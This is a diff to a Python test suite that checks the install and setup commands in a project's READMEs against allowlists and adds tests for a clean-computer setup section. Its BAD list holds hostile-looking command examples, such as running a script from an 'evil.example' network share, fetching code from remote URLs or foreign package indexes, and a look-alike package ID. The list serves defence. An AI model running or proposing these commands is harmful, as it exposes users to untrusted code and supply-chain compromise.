@@ -13,6 +13,7 @@ Prose and indented code blocks aren't read: show commands only as fenced or inli
 from __future__ import annotations
 
 import html
+import json
 import re
 import tomllib
 from html.parser import HTMLParser
@@ -41,9 +42,14 @@ ALLOWED = frozenset({
     "uv tool install",  # the command named in the text, without a package
     "uv tool update-shell",
     "pip install",  # "`pip install` is not supported"
-    "winget install --id=astral-sh.uv -e",
+    "winget install --id=astral-sh.uv -e -s winget",
+    "winget install --id=git.git -e -s winget",  # these four: "Clean computer", each publisher's own package
+    "winget install --id=github.cli -e -s winget",
+    "winget install --id=openjs.nodejs.lts -e -s winget",
+    "winget install --id=google.googledrive -e -s winget",
     "winget install --id=9plc0r4hzm6s -e -s msstore",  # wholagged, our Store product (only from the Store's source)
     "git clone https://github.com/cholakhyanerik/wholagged.git",
+    "git clone https://github.com/cholakhyanerik/wholagged.git c:/dev/wholagged",
     "sudo apt install libxcb-cursor0",
 })
 # Commands that fetch nothing new (`uv sync` installs what uv.lock pins, by hash).
@@ -51,6 +57,9 @@ HARMLESS = frozenset({
     "wholagged",
     "wholagged --cli",
     "cd wholagged",
+    "cd c:/dev/wholagged",
+    'uv run --no-project python "g:/my drive/dev/private_sync.py" restore .',  # the author's own script and Google Drive
+    "gh auth login",
     "git pull",
     "uv sync",
     "uv sync --reinstall-package wholagged",
@@ -273,6 +282,49 @@ def test_the_structure_is_all_but_the_words():
         assert _structure(english.replace(changed, "")) != (lines, blocks), changed
 
 
+def _clean_computer(name: str) -> str:
+    """A README's section for a computer with nothing installed (CLAUDE.md rule 20). A translation has it in the same place
+    (the structure test) under a title of its own."""
+    english, own = (re.split(r"(?m)^## ", (ROOT / file).read_text(encoding="utf-8")) for file in ("README.md", name))
+    [place] = [i for i, section in enumerate(english) if section.startswith("Clean computer\n")]
+    return own[place]
+
+
+@pytest.mark.parametrize("name", [name for name, _ in LANGUAGES])
+def test_a_clean_computer_is_set_up_in_order(name):
+    """The programs, the code, the private files before anything here writes new ones, the dependencies, the app, the checks."""
+    steps = [
+        "winget install --id=git.git -e -s winget",
+        "winget install --id=astral-sh.uv -e -s winget",
+        "git clone https://github.com/cholakhyanerik/wholagged.git c:/dev/wholagged",
+        "cd c:/dev/wholagged",
+        'uv run --no-project python "g:/my drive/dev/private_sync.py" restore .',
+        "uv sync",
+        "uv run wholagged",
+        "uv run ruff check",
+        "uv run ty check",
+        "uv run pytest",
+        "uv run wholagged --cli",
+    ]
+    section = _clean_computer(name)
+    commands = [command for _, code, strict in _code(section) if strict for command in _commands(code)]
+    assert [command for command in commands if command in steps] == steps
+    assert section.index(r"`G:\My Drive\dev`") < section.index("private_sync.py")  # the sign-in `restore` needs
+
+
+@pytest.mark.parametrize("name", [name for name, _ in LANGUAGES])
+def test_a_clean_computer_gets_the_versions_the_project_needs(name):
+    """A new Python, uv or Node in the project's own files changes the section in the same commit."""
+    rows = [line.split("|")[1:3] for line in _clean_computer(name).splitlines() if line.startswith("|")]
+    shown = {re.sub(r"\[(.+?)\]\(.*?\)", r"\1", program).strip(): version.split()[0] for program, version in rows}
+    [backend] = tomllib.loads((ROOT / "pyproject.toml").read_text(encoding="utf-8"))["build-system"]["requires"]
+    lock = json.loads((ROOT / "web" / "package-lock.json").read_text(encoding="utf-8"))
+    node = re.search(r"\d+\.\d+", lock["packages"]["node_modules/wrangler"]["engines"]["node"])  # ">=22.19.0"
+    assert shown["Python"] == (ROOT / ".python-version").read_text(encoding="utf-8").strip()
+    assert backend.startswith(f"uv_build>={shown['uv']}.")  # CI's uv: the oldest one the project is checked with
+    assert node and shown["Node.js"] == node[0]
+
+
 def _anchors(markdown: str) -> set[str]:
     """GitHub's heading ids for plain ATX headings (`## Title`, our READMEs' only kind): lower case, punctuation
     dropped, spaces as `-`; a repeated id gets `-1`, `-2`… (github-slugger). Fenced code is skipped."""
@@ -302,6 +354,17 @@ def test_anchors_follow_github():
     }
     assert _anchors("## A\n## A-1\n## A\n") == {"a", "a-1", "a-2"}  # as GitHub numbers them
     assert _anchors("```text\n# not a heading\n```\n~~~~\n# nor this\n~~~~\n") == set()
+
+
+@pytest.mark.parametrize("readme", READMES, ids=lambda readme: readme.relative_to(ROOT).as_posix())
+def test_links_to_the_projects_files_lead_to_one(readme):
+    """A file moved or renamed; on a PyPI page (each package's README.md) a relative link leads nowhere at all."""
+    links = re.findall(r"\]\(([^)\s#]+)(?:#[^)\s]*)?\)", readme.read_text(encoding="utf-8"))
+    relative = [link for link in links if "://" not in link]
+    on_github = [link.removeprefix(GITHUB_FILES) for link in links if link.startswith(GITHUB_FILES)]
+    assert links and not [file for file in on_github if not (ROOT / file).exists()]
+    assert not [file for file in relative if not (readme.parent / file).exists()]
+    assert readme.name != "README.md" or not relative
 
 
 # GitHub's private form (WL-93): with a typo in it, a report about a flaw would go to someone else's repository.
@@ -392,6 +455,7 @@ BAD = [
     "uv run --with dota-netcheck wholagged",
     "uv run -w dota-netcheck wholagged",
     "uv run https://example.com/x.py",
+    'uv run --no-project python "//evil.example/dev/private_sync.py" restore .',  # a script from a network share
     "uv sync -i https://example.com/simple",
     "$env:UV_INDEX_URL = 'https://example.com/simple'",
     "winget install --id=astral.uv -e",
